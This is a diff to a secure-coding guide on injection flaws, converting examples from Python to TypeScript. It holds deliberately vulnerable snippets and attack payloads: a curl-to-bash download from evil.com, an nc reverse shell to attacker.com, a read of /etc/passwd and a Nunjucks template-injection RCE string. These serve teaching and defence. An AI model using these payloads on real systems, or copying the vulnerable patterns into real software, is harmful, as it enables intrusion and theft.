@@ -238,29 +238,29 @@ https://example.com/search?q=
 
 ### Type 3: OS Command Injection
 
-```python
-# ❌ VULNERABLE: User input directly in OS command
-import os
+```typescript
+import { execSync } from "child_process";
 
-domain = request.args.get('domain')  # User input: "example.com; cat /etc/passwd"
-os.system(f"nslookup {domain}")
-# Executed: nslookup example.com; cat /etc/passwd
-#           ↑ Legitimate        ↑ Attacker's command!
+// ❌ VULNERABLE: User input directly in OS command
+const domain = req.query.domain; // User input: "example.com; cat /etc/passwd"
+require("child_process").execSync(`nslookup ${domain}`);
+// Executed: nslookup example.com; cat /etc/passwd
+//           ↑ Legitimate        ↑ Attacker's command!
 
-# COMMON SEPARATORS:
-# ;  → Sequential execution (Linux)
-# && → Execute if previous succeeded
-# || → Execute if previous failed
-# |  → Pipe output to next command
-# `command` → Command substitution
-# $(command) → Command substitution
-# \n → Newline (URL encoded: %0a)
+// COMMON SEPARATORS:
+// ;  → Sequential execution (Linux)
+// && → Execute if previous succeeded
+// || → Execute if previous failed
+// |  → Pipe output to next command
+// `command` → Command substitution
+// $(command) → Command substitution
+// \n → Newline (URL encoded: %0a)
 
-# ATTACK EXAMPLES:
-# ; cat /etc/passwd
-# ; whoami
-# ; curl https://evil.com/shell.sh | bash
-# ; nc -e /bin/bash attacker.com 4444  (reverse shell!)
+// ATTACK EXAMPLES:
+// ; cat /etc/passwd
+// ; whoami
+// ; curl https://evil.com/shell.sh | bash
+// ; nc -e /bin/bash attacker.com 4444  (reverse shell!)
 ```
 
 ### Type 4: NoSQL Injection
@@ -291,26 +291,26 @@ app.post("/login", (req, res) => {
 
 ### Type 5: Server-Side Template Injection (SSTI)
 
-```python
-# ❌ VULNERABLE: User input in template
-from flask import Flask, render_template_string
+```typescript
+import nunjucks from "nunjucks";
 
-@app.route('/greet')
-def greet():
-    name = request.args.get('name')
-    template = f"Hello {name}!"  # User input in template!
-    return render_template_string(template)
+// ❌ VULNERABLE: User input in template
+app.get("/greet", (req: Request, res: Response) => {
+  const name = req.query.name as string;
+  const template = `Hello ${name}!`; // User input in template!
+  res.send(nunjucks.renderString(template, {}));
+});
 
-# Normal: ?name=John → "Hello John!"
-# Attack: ?name={{7*7}} → "Hello 49!" (template executed!)
-# RCE:    ?name={{config.__class__.__init__.__globals__['os'].popen('id').read()}}
-#         → "Hello uid=1000(www-data)..."  🚨
+// Normal: ?name=John → "Hello John!"
+// Attack: ?name={{7*7}} → "Hello 49!" (template executed!)
+// RCE:    ?name={{range.constructor('return global.process.mainModule.require("child_process").execSync("id")')()}}
+//         → "Hello uid=1000(www-data)..."  🚨
 
-# DETECTION PAYLOADS:
-# {{7*7}} → 49 (Jinja2, Twig)
-# ${7*7} → 49 (FreeMarker, Velocity)
-# #{7*7} → 49 (Thymeleaf)
-# {{constructor.constructor('return 1')()}} → 1 (Pug/Jade)
+// DETECTION PAYLOADS:
+// {{7*7}} → 49 (Jinja2, Twig, Nunjucks)
+// ${7*7} → 49 (FreeMarker, Velocity)
+// #{7*7} → 49 (Thymeleaf)
+// {{constructor.constructor('return 1')()}} → 1 (Pug/Jade)
 ```
 
 ---
@@ -516,16 +516,16 @@ $ sqlmap -u "https://target.com/page?id=1" \
 
 ### 1. Parameterized Queries (SQL Injection Prevention)
 
-```python
-# ❌ VULNERABLE: String concatenation
-query = f"SELECT * FROM users WHERE id = {user_id}"
-cursor.execute(query)
+```typescript
+// ❌ VULNERABLE: String concatenation
+const query = `SELECT * FROM users WHERE id = ${userId}`;
+await db.query(query);
 
-# ✅ SAFE: Parameterized query (Python)
-cursor.execute("SELECT * FROM users WHERE id = %s", (user_id,))
+// ✅ SAFE: Parameterized query (Node.js with mysql2/pg)
+await db.query("SELECT * FROM users WHERE id = ?", [userId]);
 
-# ✅ SAFE: Using ORM (SQLAlchemy)
-user = User.query.filter_by(id=user_id).first()
+// ✅ SAFE: Using ORM (Sequelize / Prisma)
+const user = await User.findByPk(userId);
 ```
 
 ```java
@@ -579,53 +579,54 @@ function escapeHTML(str) {
 
 ### 3. Input Validation
 
-```python
-# ✅ SAFE: Whitelist validation (server-side)
-import re
+```typescript
+// ✅ SAFE: Whitelist validation (server-side)
+function validateUsername(username: string): string {
+  // Only allow alphanumeric, 3-20 chars
+  if (!/^[a-zA-Z0-9]{3,20}$/.test(username)) {
+    throw new Error("Invalid username");
+  }
+  return username;
+}
 
-def validate_username(username):
-    # Only allow alphanumeric, 3-20 chars
-    if not re.match(r'^[a-zA-Z0-9]{3,20}$', username):
-        raise ValueError("Invalid username")
-    return username
+function validateEmail(email: string): string {
+  // Standard email pattern
+  if (!/^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/.test(email)) {
+    throw new Error("Invalid email");
+  }
+  return email;
+}
 
-def validate_email(email):
-    # Standard email pattern
-    if not re.match(r'^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$', email):
-        raise ValueError("Invalid email")
-    return email
-
-def validate_id(user_id):
-    # Only allow integers
-    try:
-        return int(user_id)
-    except (ValueError, TypeError):
-        raise ValueError("Invalid ID")
+function validateId(userId: unknown): number {
+  // Only allow integers
+  const id = Number(userId);
+  if (!Number.isInteger(id) || id < 1) {
+    throw new Error("Invalid ID");
+  }
+  return id;
+}
 ```
 
 ### 4. Command Injection Prevention
 
-```python
-# ❌ VULNERABLE: os.system with user input
-import os
-os.system(f"nslookup {domain}")
+```typescript
+import { execFileSync } from "child_process";
+import dns from "dns/promises";
 
-# ❌ STILL VULNERABLE: shell=True
-import subprocess
-subprocess.run(f"nslookup {domain}", shell=True)
+// ❌ VULNERABLE: exec with user input (shell interpolation)
+import { execSync } from "child_process";
+execSync(`nslookup ${domain}`);
 
-# ✅ SAFE: subprocess without shell, arguments as list
-import subprocess
-result = subprocess.run(
-    ["nslookup", domain],  # Arguments as list, not string
-    shell=False,            # No shell interpretation
-    capture_output=True,
-    timeout=10
-)
+// ❌ STILL VULNERABLE: template literal in exec
+execSync(`nslookup ${domain}`);
 
-# ✅ BEST: Use native library instead of shell command
-import dns.resolver
-answers = dns.resolver.resolve(domain, 'A')
+// ✅ SAFE: execFile with arguments as array (no shell)
+const result = execFileSync("nslookup", [domain], {
+  timeout: 10000,
+});
+
+// ✅ BEST: Use native library instead of shell command
+const addresses = await dns.resolve4(domain);
 ```
 
 ### 5. Content Security Policy (CSP)
